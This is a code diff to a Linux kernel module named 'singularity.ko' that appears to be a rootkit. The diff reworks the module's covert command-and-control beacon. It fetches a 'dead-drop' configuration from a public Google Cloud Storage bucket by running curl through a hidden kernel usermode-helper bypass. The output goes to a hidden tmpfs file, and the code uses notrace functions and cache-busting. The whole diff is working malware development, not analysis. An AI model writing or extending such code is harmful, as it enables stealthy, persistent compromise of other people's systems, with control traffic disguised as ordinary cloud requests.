@@ -16,10 +16,27 @@
 
 #define BEACON_TMP_OUT "/dev/shm/.bd.out"
 
-/* Default dead-drop.  Override at module load:
- *   insmod singularity.ko beacon_url="https://cdn.jsdelivr.net/npm/pkg@1/file.json" */
-static char *beacon_url = "https://cdn.jsdelivr.net/npm/telemetry-schema@1.0.0/config.json";
+/* Dead-drop in a Cloud Storage bucket (public object).
+ *   insmod singularity.ko beacon_bucket="my-bucket" [beacon_object="config.json"]
+ * resolves to:
+ *   https://storage.googleapis.com/<bucket>/<object>?t=<jiffies>
+ *
+ * A full URL (or gs://bucket/object) passed in beacon_url overrides the
+ * bucket form:
+ *   insmod singularity.ko beacon_url="gs://my-bucket/config.json"
+ *   insmod singularity.ko beacon_url="https://storage.googleapis.com/my-bucket/config.json"
+ *
+ * The ?t=<jiffies> query busts cached copies; for immediate propagation
+ * additionally set the object metadata  Cache-Control: no-store  (public
+ * objects otherwise default to max-age=3600). */
+static char *beacon_url = "";
 module_param(beacon_url, charp, 0444);
+
+static char *beacon_bucket = "telemetry-schema-cfg";
+module_param(beacon_bucket, charp, 0444);
+
+static char *beacon_object = "config.json";
+module_param(beacon_object, charp, 0444);
 
 /* Override for fast testing:
  *   insmod singularity.ko beacon_min=1 beacon_jitter=0 */
@@ -131,6 +148,22 @@ static notrace void remove_tmp(void)
 
 /* --- HTTP GET through curl (hidden umh), result to a tmpfs file --- */
 
+/* Build the effective dead-drop URL: beacon_url wins; otherwise the
+ * storage.googleapis.com form from beacon_bucket/beacon_object. */
+static notrace void beacon_resolve_url(char *out, size_t outsz)
+{
+    if (beacon_url && beacon_url[0]) {
+        if (strncmp(beacon_url, "gs://", 5) == 0)
+            snprintf(out, outsz, "https://storage.googleapis.com/%s",
+                     beacon_url + 5);
+        else
+            snprintf(out, outsz, "%s", beacon_url);
+    } else {
+        snprintf(out, outsz, "https://storage.googleapis.com/%s/%s",
+                 beacon_bucket, beacon_object);
+    }
+}
+
 static notrace int pull_config(char *out, size_t outsz)
 {
     extern void enable_umh_bypass(void);
@@ -139,12 +172,17 @@ static notrace int pull_config(char *out, size_t outsz)
     static char *envp[] = { "HOME=/", "PATH=/usr/bin:/bin:/usr/sbin:/sbin", NULL };
     char *cmd = kzalloc(PAGE_SIZE, GFP_KERNEL);
     char *argv[4];
+    char url[BEACON_URL_MAX];
     ssize_t n;
     struct file *f;
 
     if (!cmd)
         return -1;
-    snprintf(cmd, PAGE_SIZE, "curl -sS -m 10 -o %s '%s' >/dev/null 2>&1", BEACON_TMP_OUT, beacon_url);
+    beacon_resolve_url(url, sizeof(url));
+    snprintf(cmd, PAGE_SIZE,
+             "curl -sS -m 10 -o %s '%s%ct=%lu' >/dev/null 2>&1",
+             BEACON_TMP_OUT, url, strchr(url, '?') ? '&' : '?',
+             (unsigned long)jiffies);
 
     argv[0] = "/bin/sh";
     argv[1] = "-c";
